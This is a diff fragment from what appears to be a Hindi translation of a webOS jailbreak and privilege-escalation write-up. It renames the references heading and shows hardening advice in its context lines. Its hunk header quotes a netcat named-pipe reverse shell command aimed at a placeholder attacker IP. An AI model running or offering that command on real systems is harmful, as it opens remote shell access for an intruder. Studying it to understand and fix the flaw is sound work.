@@ -71,7 +71,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - इस श्रेणी के bugs unprivileged client state (TIDs) से प्राप्त values पर भरोसा करने और उन्हें privileged signal handlers या logic से bind करने के कारण उत्पन्न होती है।<sup>[[1]](#references)</sup>
 - socket पर credentials लागू करके, message formats को validate करके और privileged operations को externally supplied thread identifiers से decouple करके harden करें।
 
-## References
+## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
 - [1] [मज़े के लिए webOS Jailbreak (सिर्फ मज़े के लिए)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal, Authentication Bypass और Full Device Takeover (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
